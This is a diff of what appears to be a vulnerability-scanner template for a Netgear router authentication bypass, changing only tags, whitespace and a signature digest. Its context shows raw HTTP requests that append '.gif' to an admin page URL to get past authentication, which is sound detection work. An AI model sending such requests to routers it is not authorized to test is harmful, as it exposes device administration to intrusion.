@@ -12,9 +12,9 @@ info:
     cvss-metrics: CVSS:3.0/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H
     cvss-score: 8.1
     cwe-id: CWE-287
-  tags: netgear,auth-bypass,router
   metadata:
     max-request: 2
+  tags: netgear,auth-bypass,router,vuln
 
 http:
   - raw:
@@ -22,7 +22,6 @@ http:
         GET /WAN_wan.htm?.gif HTTP/1.1
         Host: {{Hostname}}
         Accept: */*
-
       - |
         GET /WAN_wan.htm?.gif HTTP/1.1
         Host: {{Hostname}}
@@ -37,5 +36,4 @@ http:
       - type: word
         words:
           - "<title>WAN Setup</title>"
-
-# Enhanced by md on 2022/10/19
+# digest: 4a0a00473045022100cfc373ae5f9ea62d4ded050456957385abe171c95292b3b71cbb154190a3026402202881e1be1949691f22f9e58ebe07cf18da4fdd5b2eaf4c2a50144dc55d124181:922c64590222798bb761d5b6d8e72950
